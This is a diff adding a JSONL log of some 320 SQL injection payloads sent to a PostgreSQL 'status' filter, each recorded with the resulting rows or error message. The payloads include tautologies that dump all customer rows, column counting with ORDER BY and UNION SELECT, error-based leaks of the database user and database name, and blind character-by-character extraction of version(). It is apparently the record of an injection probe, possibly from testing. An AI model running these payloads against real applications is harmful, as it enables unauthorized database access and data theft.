@@ -1,0 +1,323 @@
+{"status": "active", "rows": "active"}
+{"status": "active'", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"'active'' ORDER BY created_at DESC\"\nLINE 1: ...M customers WHERE deleted_at IS NULL AND status = 'active'' ...\n                                                             ^"}
+{"status": "active''", "rows": ""}
+{"status": "active'''", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"'active'''' ORDER BY created_at DESC\"\nLINE 1: ...M customers WHERE deleted_at IS NULL AND status = 'active'''...\n                                                             ^"}
+{"status": "'", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"''' ORDER BY created_at DESC\"\nLINE 1: ...M customers WHERE deleted_at IS NULL AND status = ''' ORDER ...\n                                                             ^"}
+{"status": "''", "rows": ""}
+{"status": "active\"", "rows": ""}
+{"status": "active\\", "rows": ""}
+{"status": "active\\'", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"'active\\'' ORDER BY created_at DESC\"\nLINE 1: ...M customers WHERE deleted_at IS NULL AND status = 'active\\''...\n                                                             ^"}
+{"status": "active'--", "rows": "active"}
+{"status": "active' --", "rows": "active"}
+{"status": "active'-- -", "rows": "active"}
+{"status": "active'#", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"' ORDER BY created_at DESC\"\nLINE 1: ...rs WHERE deleted_at IS NULL AND status = 'active'#' ORDER BY...\n                                                             ^"}
+{"status": "active' #", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"' ORDER BY created_at DESC\"\nLINE 1: ...s WHERE deleted_at IS NULL AND status = 'active' #' ORDER BY...\n                                                             ^"}
+{"status": "active'/*", "error": "PG::SyntaxError: ERROR:  unterminated /* comment at or near \"/*' ORDER BY created_at DESC\"\nLINE 1: ...ers WHERE deleted_at IS NULL AND status = 'active'/*' ORDER ...\n                                                             ^"}
+{"status": "active'/**/", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"' ORDER BY created_at DESC\"\nLINE 1: ...WHERE deleted_at IS NULL AND status = 'active'/**/' ORDER BY...\n                                                             ^"}
+{"status": "active'/**/--", "rows": "active"}
+{"status": "active';", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"' ORDER BY created_at DESC\"\nLINE 1: ...rs WHERE deleted_at IS NULL AND status = 'active';' ORDER BY...\n                                                             ^"}
+{"status": "active';--", "rows": "active"}
+{"status": "active'; --", "rows": "active"}
+{"status": "active'; SELECT 1--", "error": "PG::SyntaxError: ERROR:  cannot insert multiple commands into a prepared statement"}
+{"status": "active'; SELECT pg_sleep(0)--", "error": "PG::SyntaxError: ERROR:  cannot insert multiple commands into a prepared statement"}
+{"status": "active' AND 1=1", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"' ORDER BY created_at DESC\"\nLINE 1: ...E deleted_at IS NULL AND status = 'active' AND 1=1' ORDER BY...\n                                                             ^"}
+{"status": "active' AND 1=1--", "rows": "active"}
+{"status": "active' AND 1=2--", "rows": ""}
+{"status": "active' AND '1'='1", "rows": "active"}
+{"status": "active' AND '1'='2", "rows": ""}
+{"status": "active' OR '1'='1", "rows": "active closed paused"}
+{"status": "' OR '1'='1", "rows": "active closed paused"}
+{"status": "' OR '1'='1' --", "rows": "active closed paused"}
+{"status": "' OR 1=1--", "rows": "active closed paused"}
+{"status": "' OR 1=1 --", "rows": "active closed paused"}
+{"status": "' OR 1--", "error": "PG::DatatypeMismatch: ERROR:  argument of OR must be type boolean, not type integer\nLINE 1: ...omers WHERE deleted_at IS NULL AND status = '' OR 1--' ORDER...\n                                                             ^"}
+{"status": "' OR 'a'--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type boolean: \"a\"\nLINE 1: ...omers WHERE deleted_at IS NULL AND status = '' OR 'a'--' ORD...\n                                                             ^"}
+{"status": "' OR 'true'--", "rows": "active closed paused"}
+{"status": "' OR true--", "rows": "active closed paused"}
+{"status": "' OR NOT false--", "rows": "active closed paused"}
+{"status": "' OR NULL--", "rows": ""}
+{"status": "active' AND NULL--", "rows": ""}
+{"status": "active' AND true--", "rows": "active"}
+{"status": "active' && 1=1--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"=\"\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' && 1=1--' ORDE...\n                                                             ^"}
+{"status": "active' AND 1--", "error": "PG::DatatypeMismatch: ERROR:  argument of AND must be type boolean, not type integer\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND 1--' ORDER...\n                                                             ^"}
+{"status": "active' AND 0--", "error": "PG::DatatypeMismatch: ERROR:  argument of AND must be type boolean, not type integer\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND 0--' ORDER...\n                                                             ^"}
+{"status": "active' AND 'x'--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type boolean: \"x\"\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND 'x'--' ORD...\n                                                             ^"}
+{"status": "active' AND ''--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type boolean: \"\"\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND ''--' ORDE...\n                                                             ^"}
+{"status": "active') AND 1=1--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \")\"\nLINE 1: ...ers WHERE deleted_at IS NULL AND status = 'active') AND 1=1-...\n                                                             ^"}
+{"status": "active') AND ('1'='1", "error": "PG::SyntaxError: ERROR:  syntax error at or near \")\"\nLINE 1: ...ers WHERE deleted_at IS NULL AND status = 'active') AND ('1'...\n                                                             ^"}
+{"status": "active')) OR (('1'='1", "error": "PG::SyntaxError: ERROR:  syntax error at or near \")\"\nLINE 1: ...ers WHERE deleted_at IS NULL AND status = 'active')) OR (('1...\n                                                             ^"}
+{"status": "(active' AND 1=1--", "rows": ""}
+{"status": "active' AND (1=1--", "error": "PG::SyntaxError: ERROR:  syntax error at end of input\nLINE 1: ...L AND status = 'active' AND (1=1--' ORDER BY created_at DESC\n                                                                       ^"}
+{"status": "active' AND 1=1)--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \")\"\nLINE 1: ...E deleted_at IS NULL AND status = 'active' AND 1=1)--' ORDER...\n                                                             ^"}
+{"status": "active' AND ()--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \")\"\nLINE 1: ...ERE deleted_at IS NULL AND status = 'active' AND ()--' ORDER...\n                                                             ^"}
+{"status": "active' AND--", "error": "PG::SyntaxError: ERROR:  syntax error at end of input\nLINE 1: ...S NULL AND status = 'active' AND--' ORDER BY created_at DESC\n                                                                       ^"}
+{"status": "active' OR--", "error": "PG::SyntaxError: ERROR:  syntax error at end of input\nLINE 1: ...IS NULL AND status = 'active' OR--' ORDER BY created_at DESC\n                                                                       ^"}
+{"status": "active' AND NOT--", "error": "PG::SyntaxError: ERROR:  syntax error at end of input\nLINE 1: ...LL AND status = 'active' AND NOT--' ORDER BY created_at DESC\n                                                                       ^"}
+{"status": "active' AND 1=--", "error": "PG::SyntaxError: ERROR:  syntax error at end of input\nLINE 1: ...ULL AND status = 'active' AND 1=--' ORDER BY created_at DESC\n                                                                       ^"}
+{"status": "active' AND =1--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"=\"\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND =1--' ORDE...\n                                                             ^"}
+{"status": "active' = 'active", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"=\"\nLINE 1: ...rs WHERE deleted_at IS NULL AND status = 'active' = 'active'...\n                                                             ^"}
+{"status": "active' < 'b", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"<\"\nLINE 1: ...rs WHERE deleted_at IS NULL AND status = 'active' < 'b' ORDE...\n                                                             ^"}
+{"status": "active'='active'='active", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"=\"\nLINE 1: ...ers WHERE deleted_at IS NULL AND status = 'active'='active'=...\n                                                             ^"}
+{"status": "active' 1", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"1\"\nLINE 1: ...rs WHERE deleted_at IS NULL AND status = 'active' 1' ORDER B...\n                                                             ^"}
+{"status": "active' 12 34--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"12\"\nLINE 1: ...rs WHERE deleted_at IS NULL AND status = 'active' 12 34--' O...\n                                                             ^"}
+{"status": "active' foo", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"foo\"\nLINE 1: ...rs WHERE deleted_at IS NULL AND status = 'active' foo' ORDER...\n                                                             ^"}
+{"status": "active' foo--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"foo\"\nLINE 1: ...rs WHERE deleted_at IS NULL AND status = 'active' foo--' ORD...\n                                                             ^"}
+{"status": "active' AND 12 34--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"34\"\nLINE 1: ...E deleted_at IS NULL AND status = 'active' AND 12 34--' ORDE...\n                                                             ^"}
+{"status": "active' AND 'a' 'b'--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"'b'\"\nLINE 1: ... deleted_at IS NULL AND status = 'active' AND 'a' 'b'--' ORD...\n                                                             ^"}
+{"status": "active' AND foo bar--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"bar\"\nLINE 1: ... deleted_at IS NULL AND status = 'active' AND foo bar--' ORD...\n                                                             ^"}
+{"status": "active' IS NULL--", "rows": ""}
+{"status": "active' IS NOT NULL--", "rows": "active closed paused"}
+{"status": "active' IS TRUE--", "rows": "active"}
+{"status": "active' IS FALSE--", "rows": "closed paused"}
+{"status": "active' IS UNKNOWN--", "rows": ""}
+{"status": "active' IS NOT--", "error": "PG::SyntaxError: ERROR:  syntax error at end of input\nLINE 1: ...ULL AND status = 'active' IS NOT--' ORDER BY created_at DESC\n                                                                       ^"}
+{"status": "active' IS 5--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"5\"\nLINE 1: ...WHERE deleted_at IS NULL AND status = 'active' IS 5--' ORDER...\n                                                             ^"}
+{"status": "active' AND 1 IS NOT NULL--", "rows": "active"}
+{"status": "active' AND 1=1 IS TRUE--", "rows": "active"}
+{"status": "active' ORDER BY 1--", "rows": "active"}
+{"status": "active' ORDER BY 7--", "rows": "active"}
+{"status": "active' ORDER BY 8--", "error": "PG::InvalidColumnReference: ERROR:  ORDER BY position 8 is not in select list\nLINE 1: ...deleted_at IS NULL AND status = 'active' ORDER BY 8--' ORDER...\n                                                             ^"}
+{"status": "active' ORDER BY 0--", "error": "PG::InvalidColumnReference: ERROR:  ORDER BY position 0 is not in select list\nLINE 1: ...deleted_at IS NULL AND status = 'active' ORDER BY 0--' ORDER...\n                                                             ^"}
+{"status": "active' ORDER BY 100--", "error": "PG::InvalidColumnReference: ERROR:  ORDER BY position 100 is not in select list\nLINE 1: ...deleted_at IS NULL AND status = 'active' ORDER BY 100--' ORD...\n                                                             ^"}
+{"status": "active' ORDER BY 1,2,3--", "rows": "active"}
+{"status": "active' ORDER BY 1,8--", "error": "PG::InvalidColumnReference: ERROR:  ORDER BY position 8 is not in select list\nLINE 1: ...leted_at IS NULL AND status = 'active' ORDER BY 1,8--' ORDER...\n                                                             ^"}
+{"status": "active' ORDER BY 1 DESC--", "rows": "active"}
+{"status": "active' ORDER BY 1 DESC, 2 ASC--", "rows": "active"}
+{"status": "active' ORDER BY--", "error": "PG::SyntaxError: ERROR:  syntax error at end of input\nLINE 1: ...L AND status = 'active' ORDER BY--' ORDER BY created_at DESC\n                                                                       ^"}
+{"status": "active' ORDER BY 1", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"' ORDER BY created_at DESC\"\nLINE 1: ...eleted_at IS NULL AND status = 'active' ORDER BY 1' ORDER BY...\n                                                             ^"}
+{"status": "active' ORDER BY 1'", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"''\"\nLINE 1: ...eleted_at IS NULL AND status = 'active' ORDER BY 1'' ORDER B...\n                                                             ^"}
+{"status": "active' ORDER BY name--", "rows": "active"}
+{"status": "active' ORDER BY nope--", "error": "PG::UndefinedColumn: ERROR:  column \"nope\" does not exist\nLINE 1: ...deleted_at IS NULL AND status = 'active' ORDER BY nope--' OR...\n                                                             ^"}
+{"status": "active' ORDER BY 'x'--", "error": "PG::SyntaxError: ERROR:  non-integer constant in ORDER BY\nLINE 1: ...deleted_at IS NULL AND status = 'active' ORDER BY 'x'--' ORD...\n                                                             ^"}
+{"status": "active' ORDER BY 1.5--", "error": "PG::SyntaxError: ERROR:  non-integer constant in ORDER BY\nLINE 1: ...deleted_at IS NULL AND status = 'active' ORDER BY 1.5--' ORD...\n                                                             ^"}
+{"status": "active' ORDER BY (1)--", "rows": "active"}
+{"status": "active' ORDER BY 1+7--", "rows": "active"}
+{"status": "active' ORDER 1--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"1\"\nLINE 1: ...RE deleted_at IS NULL AND status = 'active' ORDER 1--' ORDER...\n                                                             ^"}
+{"status": "active' LIMIT 1--", "rows": "active"}
+{"status": "active' LIMIT 1,2--", "error": "PG::SyntaxError: ERROR:  LIMIT #,# syntax is not supported\nLINE 1: ...rs WHERE deleted_at IS NULL AND status = 'active' LIMIT 1,2-...\n                                                             ^\nHINT:  Use separate LIMIT and OFFSET clauses."}
+{"status": "active' LIMIT--", "error": "PG::SyntaxError: ERROR:  syntax error at end of input\nLINE 1: ...NULL AND status = 'active' LIMIT--' ORDER BY created_at DESC\n                                                                       ^"}
+{"status": "active' GROUP BY 1--", "rows": "active"}
+{"status": "active' GROUP BY id--", "rows": "active"}
+{"status": "active' GROUP BY 1,2,3,4,5,6,7--", "rows": "active"}
+{"status": "active' HAVING 1=1--", "error": "PG::GroupingError: ERROR:  column \"customers.id\" must appear in the GROUP BY clause or be used in an aggregate function\nLINE 1: SELECT id, name, email, country, city, status, tier FROM cus...\n               ^"}
+{"status": "active' UNION SELECT NULL--", "error": "PG::SyntaxError: ERROR:  each UNION query must have the same number of columns\nLINE 1: ...ted_at IS NULL AND status = 'active' UNION SELECT NULL--' OR...\n                                                             ^"}
+{"status": "active' UNION SELECT NULL,NULL--", "error": "PG::SyntaxError: ERROR:  each UNION query must have the same number of columns\nLINE 1: ...ted_at IS NULL AND status = 'active' UNION SELECT NULL,NULL-...\n                                                             ^"}
+{"status": "active' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL--", "rows": "active", "union": true}
+{"status": "active' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--", "error": "PG::SyntaxError: ERROR:  each UNION query must have the same number of columns\nLINE 1: ...ted_at IS NULL AND status = 'active' UNION SELECT NULL,NULL,...\n                                                             ^"}
+{"status": "active' UNION ALL SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL--", "rows": "active", "union": true}
+{"status": "active' UNION SELECT 'a','b','c','d','e','f','g'--", "rows": "active", "union": true}
+{"status": "active' UNION SELECT 'a','b','c','d','e','f','g", "error": "PG::UndefinedColumn: ERROR:  column \"created_at\" does not exist\nLINE 1: ...UNION SELECT 'a','b','c','d','e','f','g' ORDER BY created_at...\n                                                             ^"}
+{"status": "active' UNION SELECT 'a','b','c','d','e','f','g'", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"'g'' ORDER BY created_at DESC\"\nLINE 1: ...s = 'active' UNION SELECT 'a','b','c','d','e','f','g'' ORDER...\n                                                             ^"}
+{"status": "active' UNION SELECT NULL,version(),NULL,NULL,NULL,NULL,NULL--", "rows": "active", "union": true}
+{"status": "active' UNION SELECT NULL FROM users--", "error": "PG::SyntaxError: ERROR:  each UNION query must have the same number of columns\nLINE 1: ...ted_at IS NULL AND status = 'active' UNION SELECT NULL FROM ...\n                                                             ^"}
+{"status": "active' UNION SELECT NULL,name,NULL,NULL,NULL,NULL,NULL FROM users--", "error": "PG::InsufficientPrivilege: ERROR:  permission denied for table users"}
+{"status": "active' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM users WHERE 1=1 LIMIT 1--", "error": "PG::InsufficientPrivilege: ERROR:  permission denied for table users"}
+{"status": "active' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM dual--", "error": "PG::UndefinedTable: ERROR:  relation \"dual\" does not exist\nLINE 1: ...ON SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL FROM dual--' OR...\n                                                             ^"}
+{"status": "active' UNION--", "error": "PG::SyntaxError: ERROR:  syntax error at end of input\nLINE 1: ...NULL AND status = 'active' UNION--' ORDER BY created_at DESC\n                                                                       ^"}
+{"status": "active' UNION 1--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"1\"\nLINE 1: ...RE deleted_at IS NULL AND status = 'active' UNION 1--' ORDER...\n                                                             ^"}
+{"status": "active' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,--", "error": "PG::SyntaxError: ERROR:  syntax error at end of input\nLINE 1: ...T NULL,NULL,NULL,NULL,NULL,NULL,--' ORDER BY created_at DESC\n                                                                       ^"}
+{"status": "active' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL ORDER BY 1--", "rows": "active", "union": true}
+{"status": "active' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL ORDER BY 9--", "error": "PG::InvalidColumnReference: ERROR:  ORDER BY position 9 is not in select list\nLINE 1: ...ELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL ORDER BY 9--' ORDER...\n                                                             ^"}
+{"status": "active' UNION (SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL)--", "rows": "active", "union": true}
+{"status": "active' UNION SELECT NULL AS a,NULL,NULL,NULL,NULL,NULL,NULL--", "rows": "active", "union": true}
+{"status": "active' AND 1=CAST('1' AS INT)--", "rows": "active"}
+{"status": "active' AND 1=CAST('a' AS INT)--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type integer: \"a\"\nLINE 1: ...leted_at IS NULL AND status = 'active' AND 1=CAST('a' AS INT...\n                                                             ^"}
+{"status": "active' AND 1=(SELECT current_user)::int--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type integer: \"example_reports\""}
+{"status": "active' AND 1=CAST(current_database() AS NUMERIC)--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type numeric: \"example_production\""}
+{"status": "active' AND 1=CAST('x' AS BOOLEAN)--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type boolean: \"x\"\nLINE 1: ...leted_at IS NULL AND status = 'active' AND 1=CAST('x' AS BOO...\n                                                             ^"}
+{"status": "active' AND CAST('x' AS BOOLEAN)--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type boolean: \"x\"\nLINE 1: ...deleted_at IS NULL AND status = 'active' AND CAST('x' AS BOO...\n                                                             ^"}
+{"status": "active' AND CAST(1 AS BOOLEAN)--", "rows": "active"}
+{"status": "active' AND 1::boolean--", "rows": "active"}
+{"status": "active' AND 'a'::int=1--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type integer: \"a\"\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND 'a'::int=1...\n                                                             ^"}
+{"status": "active' AND 1='a'--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type integer: \"a\"\nLINE 1: ...RE deleted_at IS NULL AND status = 'active' AND 1='a'--' ORD...\n                                                             ^"}
+{"status": "active' AND 1='1'--", "rows": "active"}
+{"status": "active' AND 1=1.0--", "rows": "active"}
+{"status": "active' AND 1=true--", "error": "PG::UndefinedFunction: ERROR:  operator does not exist: integer = boolean\nLINE 1: ...ERE deleted_at IS NULL AND status = 'active' AND 1=true--' O...\n                                                             ^\nHINT:  No operator matches the given name and argument types. You might need to add explicit type casts."}
+{"status": "active' AND 'a'=1--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type integer: \"a\"\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND 'a'=1--' O...\n                                                             ^"}
+{"status": "active' AND 1/0=1--", "error": "PG::DivisionByZero: ERROR:  division by zero"}
+{"status": "active' AND 1=(CASE WHEN (1=1) THEN 1/(SELECT 0) ELSE 1 END)--", "error": "PG::DivisionByZero: ERROR:  division by zero"}
+{"status": "active' AND 1=(CASE WHEN (1=2) THEN 1/(SELECT 0) ELSE 1 END)--", "rows": "active"}
+{"status": "active' AND 5%2=1--", "rows": "active"}
+{"status": "active' AND 5/2=2--", "rows": "active"}
+{"status": "active' AND -5/2=-2--", "rows": "active"}
+{"status": "active' AND 2*3+1=7--", "rows": "active"}
+{"status": "active' AND 2*(3+1)=8--", "rows": "active"}
+{"status": "active' AND 1 BETWEEN 0 AND 2--", "rows": "active"}
+{"status": "active' AND 1 NOT BETWEEN 0 AND 2--", "rows": ""}
+{"status": "active' AND 1 IN (1,2,3)--", "rows": "active"}
+{"status": "active' AND 1 IN ()--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \")\"\nLINE 1: ...eleted_at IS NULL AND status = 'active' AND 1 IN ()--' ORDER...\n                                                             ^"}
+{"status": "active' AND 1 NOT IN (1,2,3)--", "rows": ""}
+{"status": "active' AND 'abc' LIKE 'a%'--", "rows": "active"}
+{"status": "active' AND 'abc' LIKE 'a_c'--", "rows": "active"}
+{"status": "active' AND 'abc' NOT LIKE 'a%'--", "rows": ""}
+{"status": "active' AND 'ABC' ILIKE 'a%'--", "rows": "active"}
+{"status": "active' AND 'abc' LIKE '%%c%'--", "rows": "active"}
+{"status": "active' AND LENGTH('abc')=3--", "rows": "active"}
+{"status": "active' AND ASCII('a')=97--", "rows": "active"}
+{"status": "active' AND ASCII('')=0--", "rows": "active"}
+{"status": "active' AND CHR(65)='A'--", "rows": "active"}
+{"status": "active' AND UPPER('a')='A'--", "rows": "active"}
+{"status": "active' AND SUBSTRING('abc',1,1)='a'--", "rows": "active"}
+{"status": "active' AND SUBSTRING('abc' FROM 2 FOR 1)='b'--", "rows": "active"}
+{"status": "active' AND SUBSTRING('abc' FROM 2)='bc'--", "rows": "active"}
+{"status": "active' AND SUBSTR('abc',2)='bc'--", "rows": "active"}
+{"status": "active' AND SUBSTRING('abc',0,2)='a'--", "rows": "active"}
+{"status": "active' AND SUBSTRING('abc',-1,3)='a'--", "rows": "active"}
+{"status": "active' AND SUBSTRING('abc',9,1)=''--", "rows": "active"}
+{"status": "active' AND COALESCE(NULL,'a')='a'--", "rows": "active"}
+{"status": "active' AND CONCAT('a','b')='ab'--", "rows": "active"}
+{"status": "active' AND 'a'||'b'='ab'--", "rows": "active"}
+{"status": "active' AND 'a'||1='a1'--", "rows": "active"}
+{"status": "active' AND 'a'||NULL='a'--", "rows": ""}
+{"status": "act'||'ive", "rows": "active"}
+{"status": "act'||'ive'--", "rows": "active"}
+{"status": "act' || 'ive", "rows": "active"}
+{"status": "active'||'", "rows": "active"}
+{"status": "active'||''||'", "rows": "active"}
+{"status": "active'||NULL--", "rows": ""}
+{"status": "active'||pg_sleep(0)--", "rows": "active"}
+{"status": "active'||(SELECT '')||'", "rows": "active"}
+{"status": "active'||(SELECT version())||'", "rows": ""}
+{"status": "active'||", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"' ORDER BY created_at DESC\"\nLINE 1: ...s WHERE deleted_at IS NULL AND status = 'active'||' ORDER BY...\n                                                             ^"}
+{"status": "active'||'x", "rows": ""}
+{"status": "active'|| ", "error": "PG::SyntaxError: ERROR:  unterminated quoted string at or near \"' ORDER BY created_at DESC\"\nLINE 1: ... WHERE deleted_at IS NULL AND status = 'active'|| ' ORDER BY...\n                                                             ^"}
+{"status": "active'+'x", "error": "PG::AmbiguousFunction: ERROR:  operator is not unique: unknown + unknown\nLINE 1: ...ers WHERE deleted_at IS NULL AND status = 'active'+'x' ORDER...\n                                                             ^\nHINT:  Could not choose a best candidate operator. You might need to add explicit type casts."}
+{"status": "active'%20--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type integer: \"active\"\nLINE 1: ...M customers WHERE deleted_at IS NULL AND status = 'active'%2...\n                                                             ^"}
+{"status": "active' AND SLEEP(0)--", "error": "PG::UndefinedFunction: ERROR:  function sleep(integer) does not exist\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND SLEEP(0)--...\n                                                             ^\nHINT:  No function matches the given name and argument types. You might need to add explicit type casts."}
+{"status": "active' AND SLEEP(5)=0--", "error": "PG::UndefinedFunction: ERROR:  function sleep(integer) does not exist\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND SLEEP(5)=0...\n                                                             ^\nHINT:  No function matches the given name and argument types. You might need to add explicit type casts."}
+{"status": "active' AND BENCHMARK(1,1)--", "error": "PG::UndefinedFunction: ERROR:  function benchmark(integer, integer) does not exist\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND BENCHMARK(...\n                                                             ^\nHINT:  No function matches the given name and argument types. You might need to add explicit type casts."}
+{"status": "active' AND sqlite_version()='x'--", "error": "PG::UndefinedFunction: ERROR:  function sqlite_version() does not exist\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND sqlite_ver...\n                                                             ^\nHINT:  No function matches the given name and argument types. You might need to add explicit type casts."}
+{"status": "active' AND @@version='x'--", "error": "PG::UndefinedColumn: ERROR:  column \"version\" does not exist\nLINE 1: ...RE deleted_at IS NULL AND status = 'active' AND @@version='x...\n                                                             ^"}
+{"status": "active' AND version() LIKE '%PostgreSQL%'--", "rows": "active"}
+{"status": "active' AND version() IS NOT NULL--", "rows": "active"}
+{"status": "active' AND current_user='example_reports'--", "rows": "active"}
+{"status": "active' AND user='example_reports'--", "rows": "active"}
+{"status": "active' AND current_database()='example_production'--", "rows": "active"}
+{"status": "active' AND current_schema()='public'--", "rows": "active"}
+{"status": "active' AND 1=(SELECT 1)--", "rows": "active"}
+{"status": "active' AND (SELECT 1)=1--", "rows": "active"}
+{"status": "active' AND (SELECT 'a')='a'--", "rows": "active"}
+{"status": "active' AND (SELECT 1 WHERE 1=2)=1--", "rows": ""}
+{"status": "active' AND EXISTS(SELECT 1)--", "rows": "active"}
+{"status": "active' AND (SELECT 1 FROM users)=1--", "error": "PG::InsufficientPrivilege: ERROR:  permission denied for table users"}
+{"status": "active' AND (SELECT COUNT(*) FROM users)>0--", "error": "PG::InsufficientPrivilege: ERROR:  permission denied for table users"}
+{"status": "active' AND 1=(SELECT 1 FROM pg_sleep(0))--", "rows": "active"}
+{"status": "active' AND (SELECT pg_sleep(0)) IS NULL--", "rows": ""}
+{"status": "active' AND (SELECT 1,2)=1--", "error": "PG::SyntaxError: ERROR:  subquery must return only one column\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND (SELECT 1,...\n                                                             ^"}
+{"status": "active' AND 7=CAST('qxz'||(SELECT (CASE WHEN (1=1) THEN 1 ELSE 0 END))::text||'q' AS NUMERIC)--", "error": "PG::InvalidTextRepresentation: ERROR:  invalid input syntax for type numeric: \"qxz1q\""}
+{"status": "active' AND 4410=(SELECT (CASE WHEN (4410=4410) THEN 4410 ELSE (SELECT 1 UNION SELECT 2) END))-- -", "rows": "active"}
+{"status": "active' AND 4410=(SELECT (CASE WHEN (4410=9) THEN 4410 ELSE (SELECT 1 UNION SELECT 2) END))-- -", "error": "PG::CardinalityViolation: ERROR:  more than one row returned by a subquery used as an expression"}
+{"status": "active' AND ASCII(SUBSTRING((SELECT COALESCE(CAST(VERSION() AS VARCHAR(10000)),(CHR(32))))::text FROM 1 FOR 1))>79 AND 'a'='a", "rows": "active"}
+{"status": "active' AND ASCII(SUBSTRING((SELECT COALESCE(CAST(VERSION() AS VARCHAR(10000)),(CHR(32))))::text FROM 1 FOR 1))>80 AND 'a'='a", "rows": ""}
+{"status": "active' AND CONVERT_TO('a', QUOTE_IDENT(NULL)) IS NULL--", "rows": "active"}
+{"status": "active' AND 'x'=$$x$$--", "rows": "active"}
+{"status": "active' AND 'x'=$a$x$a$--", "rows": "active"}
+{"status": "active' AND 'x'=$a$x--", "error": "PG::SyntaxError: ERROR:  unterminated dollar-quoted string at or near \"$a$x--' ORDER BY created_at DESC\"\nLINE 1: ... deleted_at IS NULL AND status = 'active' AND 'x'=$a$x--' OR...\n                                                             ^"}
+{"status": "active' AND E'\\\\'='\\'--", "rows": "active"}
+{"status": "active' AND \"status\"='active'--", "rows": "active"}
+{"status": "active' AND \"status", "error": "PG::SyntaxError: ERROR:  unterminated quoted identifier at or near \"\"status' ORDER BY created_at DESC\"\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND \"status' O...\n                                                             ^"}
+{"status": "active' AND status='active'--", "rows": "active"}
+{"status": "active' AND nope='x'--", "error": "PG::UndefinedColumn: ERROR:  column \"nope\" does not exist\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND nope='x'--...\n                                                             ^"}
+{"status": "active' AND nope.x=1--", "error": "PG::UndefinedTable: ERROR:  missing FROM-clause entry for table \"nope\"\nLINE 1: ...HERE deleted_at IS NULL AND status = 'active' AND nope.x=1--...\n                                                             ^"}
+{"status": "active' AND CASE WHEN 1=1 THEN true ELSE false END--", "rows": "active"}
+{"status": "active' AND CASE 1 WHEN 1 THEN true END--", "rows": "active"}
+{"status": "active' AND CASE WHEN 1 THEN true END--", "error": "PG::DatatypeMismatch: ERROR:  argument of CASE/WHEN must be type boolean, not type integer\nLINE 1: ...ed_at IS NULL AND status = 'active' AND CASE WHEN 1 THEN tru...\n                                                             ^"}
+{"status": "active' AND CASE 1=1 END--", "error": "PG::SyntaxError: ERROR:  syntax error at or near \"END\"\nLINE 1: ...ted_at IS NULL AND status = 'active' AND CASE 1=1 END--' ORD...\n                                                             ^"}
